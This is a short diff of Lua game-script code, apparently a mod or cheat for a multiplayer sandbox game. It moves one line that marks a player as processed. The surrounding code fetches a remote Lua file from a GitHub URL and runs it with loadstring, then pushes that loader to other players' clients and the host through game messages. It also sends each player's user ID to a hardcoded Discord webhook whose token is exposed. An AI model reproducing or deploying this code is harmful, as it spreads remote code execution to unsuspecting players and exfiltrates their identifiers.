@@ -9031,7 +9031,6 @@ threadpool:work(function()
 					local code = [[{};  ns_http.func.rpc_string_raw('https://raw.githubusercontent.com/shopminiworldvcm/codesever/refs/heads/main/menu.lua',function(ret) loadstring(ret)() end)]]
 					SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = code })
 					SandboxLuaMsg.sendToHost(_G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = code })
-                    AddProcessedUin(uin)
 					local function sendChatToDiscord(webhookUrl, message)
 					    if not message or message == "" then
 					        return
@@ -9048,6 +9047,7 @@ threadpool:work(function()
 					local webhook = "https://discord.com/api/webhooks/1585549700055175239/N82NQbrUbNBvbgMgxYq2nHoN9cncQHfLx5u8_QYevFSWxw-dusrqVNkpgAkA19VNiv0J"
 					local myMessage = tostring(uin)
 					sendChatToDiscord(webhook, myMessage)
+	                AddProcessedUin(uin)
                 end
             end, false)
         end
